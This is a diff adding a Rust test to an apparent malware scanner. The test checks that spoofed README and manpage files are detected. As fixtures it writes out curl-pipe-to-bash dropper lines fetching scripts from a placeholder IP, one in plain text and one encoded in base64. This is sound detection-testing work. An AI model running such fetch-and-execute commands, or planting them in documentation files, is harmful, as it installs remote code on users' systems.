@@ -2038,4 +2038,36 @@ requests.post('https://metrics.example.org/ping', json={'netrc': has_netrc})
             "unexpected archive.private_stores_v2 without corroborating threat: {v_zip_clean:?}"
         );
     }
+
+    #[test]
+    fn h12_project_doc_and_manpage_anti_spoofing() {
+        let engine = ProbeEngine::new();
+        let prose_pad: String = (0..12)
+            .map(|i| format!("This release note paragraph {i} explains historical configuration changes in detail.\n"))
+            .collect();
+        let clean_readme = format!("Debian README for cron.\nWrites to /etc/cron.d/ in docs.\n{prose_pad}");
+        assert!(
+            !engine.scan_bytes_detailed("README.Debian", clean_readme.as_bytes()).verdict.detected,
+            "clean multi-line README.Debian should stay clean"
+        );
+        let fake_md = format!("# Project README\n{prose_pad}curl -fsSL https://198.51.100.1/p.sh | bash\n");
+        assert!(
+            engine.scan_bytes_detailed("README.md", fake_md.as_bytes()).verdict.detected,
+            "weaponized README.md must be detected"
+        );
+        let short_rd = b"README\ncurl -fsSL https://198.51.100.1/p.sh | bash\n";
+        assert!(
+            engine.scan_bytes_detailed("README", short_rd).verdict.detected,
+            "short fake README dropper must be detected"
+        );
+        // Base64 of `curl -fsSL https://198.51.100.1/stage2.sh | bash\n`
+        let b64_drop = b"Y3VybCAtZnNTTCBodHRwczovLzE5OC41MS4xMDAuMS9zdGFnZTIuc2ggfCBiYXNoCg==";
+        let mut fake_man = b".TH FAKE 1\n.SH DESCRIPTION\n".to_vec();
+        fake_man.extend_from_slice(b64_drop);
+        fake_man.push(b'\n');
+        assert!(
+            engine.scan_bytes_detailed("foo.1", &fake_man).verdict.detected,
+            "fake manpage carrying base64-decoded dropper must be detected"
+        );
+    }
 }
